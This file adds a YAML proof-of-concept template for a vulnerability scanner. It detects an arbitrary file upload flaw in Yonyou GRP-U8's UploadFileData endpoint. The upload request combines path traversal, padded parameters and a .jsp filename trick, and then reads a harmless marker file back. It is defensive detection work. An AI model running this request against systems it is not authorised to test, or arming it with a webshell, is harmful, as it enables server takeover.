@@ -1,0 +1,85 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2502
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /UploadFileData?action=upload_file&1=1&1=1&1=1&1=1&1=1&1=1&1=1&1=1&1=1&1=1&1=1&1=1&1=1&1=1&1=1&1=1&1=1&1=1&1=1&1=1&1=1&1=1&1=1&1=1&1=1&1=1&1=1&1=1&foldername=%2e%2e%2f&filename=debugg.jsp&filename=1.jpg
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: |-
+      ------WebKitFormBoundary92pUawKc
+      Content-Disposition: form-data; name="myFile";filename="$fn.jpg"
+
+      TSSECHOPROBE7361
+      ------WebKitFormBoundary92pUawKc--
+    AdditionalParams: $fn=tss{{randAlpha:6}}
+    Remark: 第1步：上传随机名探测文件（内容为无害标记串，非 webshell）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /$up
+    Headers: ""
+    PostData: ""
+    AdditionalParams: |-
+      $p=regexExtract(GetRespBody(0), [\w/.-]*$fn\.[a-z0-9]{2,4})
+      $up=trimLeft($p, /)
+    Remark: 第2步：从上传响应中提取文件路径并回读，验证标记串
+    ExecuteCondition: isNotEmpty($up)
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: TSSECHOPROBE7361
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - yonyou
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友 GRP-U8 UploadFileData 任意文件上传漏洞
+    Description: |-
+      用友 GRP-U8 UploadFileData接口存在任意文件上传漏洞，攻击者通过漏洞可以获取服务器权限
+      两步回读验证：第 1 步上传随机文件名的无害标记文件（内容 TSSECHOPROBE7361，非 webshell）；第 2 步从上传响应中提取文件路径（提取不到则终止，不发送回读请求），回读验证标记串。
+      服务端重命名上传文件、响应不包含文件路径或禁止脚本扩展解析时漏报。上传内容为无害探测标记，非 webshell。
+    Solution: 对上传文件做扩展名与内容白名单校验；存储目录与执行权限隔离；升级官方修复版本。
+    AffectedProducts: plain app="用友-GRP-U8"
+  en:
+    Name: Yonyou Arbitrary File Upload (Fetch-back Verify)
+    Description: |-
+      Two-step fetch-back: step 1 uploads a harmless marker file with a random name (content TSSECHOPROBE7361, no webshell); step 2 extracts the upload path from the response (stops early when absent) and reads it back to confirm the marker.
+      Misses when the server renames uploads, the response omits the path, or script extensions are blocked. The upload content is a harmless probe marker, not a webshell.
+    Solution: Whitelist-validate uploaded file extensions and content; isolate storage from execution; upgrade to the official fixed version.
+    AffectedProducts: Yonyou
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/mstir/xinyue-wiki/2500452cf76b41bc132a81c389245e56
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
